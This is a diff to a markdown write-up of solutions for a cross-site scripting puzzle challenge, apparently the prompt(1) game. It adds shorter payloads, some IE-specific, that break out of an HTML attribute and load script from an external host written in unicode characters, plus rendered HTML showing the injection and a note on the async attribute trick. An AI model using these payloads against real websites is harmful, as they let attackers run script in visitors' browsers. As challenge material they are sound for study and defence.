@@ -311,10 +311,21 @@ The following is a **34 chars** solution:
 ```
 "><svg/a=#"onload='/*#*/prompt(1)'
 ```
+
+**31 chars** IE specific
+```
+"><script x=#"async=#"src="//⒛₨
+```
+
+```html
+<p class="comment" title=""><script x="></p>
+<p class="comment" title=""async="></p>
+<p class="comment" title=""src="//⒛₨"></p>
+```
  
 ### Background Info
 
-None so far, this level was a classic puzzle challenge and no browser quirks were used here.
+async attribute allows to use not closed script tag for document.write
  
 ## [Level 8]
  
@@ -697,10 +708,14 @@ The following is a **94 chars** solution for Firefox:
 "><IFRAME/SRC="x:text/html;base64,ICA8U0NSSVBUIC8KU1JDCSA9SFRUUFM6UE1UMS5NTD4JPC9TQ1JJUFQJPD4=
 ```
 
-It is however possible to go even further and create a solution that requires significantly less characters and works on MSIE:
+It is however possible to go even further and create a solution that requires **25 chars** and works on MSIE:
 
 ```
-"><ſvg><ſcript/href=/〳⒕₨>
+"><script/async/src="/〳⒛₨
+```
+
+```html
+<img src=""><SCRIPT/ASYNC/SRC="/〳⒛₨">
 ```
  
 ### Background Info
